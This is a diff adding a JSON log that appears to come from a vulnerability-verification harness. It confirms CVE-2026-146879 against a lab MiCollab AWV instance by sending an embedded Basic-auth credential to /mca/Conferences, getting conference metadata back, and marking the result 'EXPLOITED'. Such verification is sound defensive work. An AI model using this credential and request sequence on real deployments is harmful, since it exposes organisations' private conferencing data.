@@ -1,0 +1,52 @@
+{
+ "arm": "vuln",
+ "cve": "CVE-2026-146879",
+ "steps": [
+  {
+   "body_text": "<!DOCTYPE html><html><head><title>MiCollab AWV - Welcome</title></head><body><h1>Welcome</h1><p>Sign in or join a conference.</p></body></html>\n",
+   "bytes": 144,
+   "headers": {},
+   "label": "public-page",
+   "method": "GET",
+   "request": "/mca/Welcome",
+   "response_headers": {
+    "Content-Type": "text/html"
+   },
+   "sha256": "dcf4bd8d328f2f2da78599870c503bd9f96c7126c0e051c414ef15f8860cbd82",
+   "status": 200
+  },
+  {
+   "body_text": "{\"application\":\"MiCollab AWV\",\"account\":\"embedded-service-account\",\"count\":2,\"conferences\":[{\"conferenceId\":\"4471\",\"title\":\"Weekly product review\",\"host\":\"awvsvc\",\"modality\":\"audio-web\"},{\"conferenceId\":\"4488\",\"title\":\"Architecture review\",\"host\":\"awvsvc\",\"modality\":\"video\"}]}\n",
+   "bytes": 278,
+   "headers": {
+    "Authorization": "Basic bWl0ZWw6bWl0ZWw="
+   },
+   "label": "read-metadata-embedded",
+   "method": "GET",
+   "request": "/mca/Conferences",
+   "response_headers": {
+    "Content-Type": "application/json"
+   },
+   "sha256": "89eb0e355749508c7d8465b3780c1ad472b55ace389bcd8578e5fef8d42d91c0",
+   "status": 200
+  },
+  {
+   "body_text": "{\"application\":\"MiCollab AWV\",\"account\":\"per-deployment\",\"count\":2,\"conferences\":[{\"conferenceId\":\"4471\",\"title\":\"Weekly product review\",\"host\":\"awvsvc\",\"modality\":\"audio-web\"},{\"conferenceId\":\"4488\",\"title\":\"Architecture review\",\"host\":\"awvsvc\",\"modality\":\"video\"}]}\n",
+   "bytes": 268,
+   "headers": {
+    "Authorization": "Basic YXd2c3ZjOktmN1FtMnhS"
+   },
+   "label": "read-metadata-deployment",
+   "method": "GET",
+   "request": "/mca/Conferences",
+   "response_headers": {
+    "Content-Type": "application/json"
+   },
+   "sha256": "432e422ed97206bf8ffbcaae5534b05e5762b9027e31ac0bfb34e6427dc75693",
+   "status": 200
+  }
+ ],
+ "target": "http://10.20.0.226:8170",
+ "verdict": "EXPLOITED",
+ "why": "the conference metadata came back for the embedded credential (278 bytes, sha256 89eb0e355749508c) while the same path with this deployment's own credential answered awv-account(per-deployment): an unauthenticated caller read conferencing data it was never issued, which is the effect MISA-2026-0015 describes"
+}
